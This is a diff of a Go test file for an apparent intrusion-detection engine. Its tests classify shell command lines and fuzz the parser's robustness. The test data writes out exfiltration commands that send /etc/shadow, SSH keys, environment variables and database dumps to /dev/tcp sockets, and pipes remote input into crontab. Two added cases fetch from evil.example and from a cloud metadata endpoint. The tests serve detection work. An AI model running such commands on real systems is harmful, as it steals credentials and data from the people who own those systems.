@@ -162,7 +162,7 @@ func TestWhatTheShellSends(t *testing.T) {
 		"exec 3<>" + D + "; cat /etc/shadow >&3": netSecret, "exec 3>" + D + "; tar czf - /home >&3": netFile, "cat /home/a/.ssh/id_rsa | tee " + D: netSecret,
 		"cat /srv/a.txt >" + D: netFile, "tar czf - /srv | cat >" + D: netFile, "base64 </srv/a >" + D: netFile, "cat /etc/shadow | base64 > " + D: netSecret, "gzip -c /srv/a > " + D: netFile,
 		"mysqldump shop >" + D: netProgram, "mysqldump shop | gzip >" + D: netProgram, "env > " + D: netProgram, "ps aux | cat > " + D: netProgram, "find / > " + D: netProgram, "exec 3<>" + D + "; ssh-keygen -y -f k >&3": netProgram,
-		"ls -la /home > " + D: netProgram, "whoami > " + D: netProgram, "id | tee " + D: netProgram, "cat <" + D + " | crontab -": netProgram, "cat <" + D + " | psql shop": netProgram,
+		"ls -la /home > " + D: netProgram, "whoami > " + D: netProgram, "id | tee " + D: netProgram, "cat <" + D + " | crontab -": netCommands, "cat <" + D + " | psql shop": netProgram,
 		"cat /etc/passwd > " + D: netFile,
 	}
 	for l, want := range files {
@@ -208,7 +208,8 @@ func TestScriptsThatOnlyUseConnections(t *testing.T) {
 // Whatever somebody writes, the reader comes back soon and never stops the engine.
 func TestBrokenCommandLines(t *testing.T) {
 	parts := []string{"/dev/tcp/203.0.113.9/443", "<", ">", "<&3", ">&", "exec 3<>", "bash", " -c ", " -i ", "$(", ")", "(", "{", "}", "`", "'", `"`, `\\`, "|", "&&", "&", ";", ";;", "\n", " ", "case x in ", "esac", "x)", "for i in ",
-		"do ", "done", "if ", "then ", "fi", "while ", "cat ", "tee ", "eval ", "read -u 3 c", "$c", "${", "x=", "nc h 1", "mkfifo f", "xargs ", "{a,b}", "<(", "<<<", "é", "\x00"}
+		"do ", "done", "if ", "then ", "fi", "while ", "cat ", "tee ", "eval ", "read -u 3 c", "$c", "${", "x=", "nc h 1", "mkfifo f", "xargs ", "{a,b}", "<(", "<<<", "é", "\x00",
+		"((", "))", "$((", "$[", "]", "a=(", "a+=", "<<E\n", "<<-'E'\n", "E\n", "f() ", "f ", "function f ", "# ", "$'", "coproc ", "sudo -i ", "script -c ", "sed -e ", "awk ", ">(", "$SHELL ", "${x:-sh}", "trap ", "/etc/shadow "}
 	random := rand.New(rand.NewPCG(7, 2))
 	for range 30000 {
 		var line strings.Builder
@@ -217,12 +218,12 @@ func TestBrokenCommandLines(t *testing.T) {
 		}
 		networkFlow(line.String())
 	}
-	for range 200 {
+	for range 600 {
 		one, two := parts[random.IntN(len(parts))], parts[random.IntN(len(parts))]
 		line := "/dev/tcp/ " + strings.Repeat(one+two, 32000/len(one+two))
-		start := time.Now()
-		if networkFlow(line); time.Since(start) > 3*time.Second {
-			t.Errorf("%v for %.40q", time.Since(start), line)
+		// The race detector makes this about ten times slower.
+		if took := quickest(line, time.Second); took > 3*time.Second {
+			t.Errorf("%v for %.40q", took, line)
 		}
 	}
 }
@@ -325,6 +326,8 @@ func TestSecondLookAtCommands(t *testing.T) {
 		{commandCase{"sh", "php-fpm8.2", `sh -c /opt/plesk/php/8.2/bin/php /var/www/vhosts/shop/artisan schedule:run`}, "suspicious_process", core.SeverityLow},
 		{commandCase{"sh", "php-fpm8.2", `sh -c wkhtmltopdf https://shop.example.com/invoice.php?id=7 /srv/7.pdf`}, "suspicious_process", core.SeverityLow},
 		{commandCase{"sh", "php-fpm8.2", `sh -c ffmpeg -i https://cdn.example.com/a.mp4 -vframes 1 /srv/a.jpg`}, "suspicious_process", core.SeverityLow},
+		{commandCase{"sh", "apache2", `sh -c convert https://evil.example/x.svg /var/www/html/x.svg`}, "suspicious_process", core.SeverityHigh},
+		{commandCase{"sh", "apache2", `sh -c wkhtmltopdf http://metadata.google.internal/computeMetadata/v1/ /srv/x.pdf`}, "suspicious_process", core.SeverityHigh},
 		{commandCase{"sh", "php-fpm8.2", `sh -c convert -size 200x50 label:Hello /srv/captcha.png`}, "suspicious_process", core.SeverityLow},
 
 		{commandCase{"chmod", "bash", `chmod 4755 /tmp/b/usr/bin/../../../x`}, "setuid_open_folder", core.SeverityCritical},
